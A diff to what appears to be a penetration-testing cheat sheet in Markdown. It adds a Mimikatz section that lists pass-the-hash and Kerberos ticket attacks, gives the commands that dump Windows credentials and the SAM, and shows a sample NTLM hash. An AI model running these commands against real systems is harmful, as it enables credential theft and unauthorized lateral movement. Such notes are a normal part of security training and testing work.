@@ -170,7 +170,40 @@ John the Ripper is a powerful open-source password-cracking tool that is widely 
     $ john --format=wpa hash.txt
     ```
 
-## wfuzz
+### wfuzz
 
-## Responder
+### Responder
+
+## Crack Password Hash
+
+### Mimikatz https://github.com/gentilkiwi/mimikatz/wiki
+
+- Capability:
+  1. **Pass the hash.** Attackers use stolen password hashes to break into other systems, allowing them to move inside a network without the actual password.
+  2. **Overpass the hash.** The attacker passes a unique key obtained from a domain controller, authenticates as the privileged user, and gains access to sensitive resources, such as databases, servers, and other critical systems.
+  3. **Pass the ticket.** Hackers use Mimikatz to break the Kerberos protocol. It passes the Kerberos ticket to another computer, allowing them to impersonate any user account and access any resource.
+  4. **Pass the key.** This type of attack is another variation of pass the hash. The attacker extracts the encryption key to break into systems instead of the password hashes and obtains sensitive credentials.
+  5. **Kerberos tickets manipulation.** Mimikatz can manipulate golden and silver Kerberos tickets to gain access to systems and services protected by Kerberos authentication.
+
+To use Mimikatz, the most important thing is the method to transfer the binary file to the target. So, please make sure you can access the target.
+
+Assume you already have the binary file on the target:
+
+```bash
+.\mimikatz # start mimikatz
+version # check system and mimikatz version
+privilege::debug # grant the current account the permissions to debug processes
+sekurlsa::logonPasswords full # show windwos user and password hash
+# sometimes, the command above won't dump the hash password, e.g. (Null)
+# We could use lsadump::sam to get hash password
+lsadump::sam
+```
+
+Then you can see the hash passwords for every user.
+
+```bash
+RID  : 000003f2 (1010)
+User : root
+  Hash NTLM: 32ed87bdb5fdc5e9cba88547376818d4
+```
 
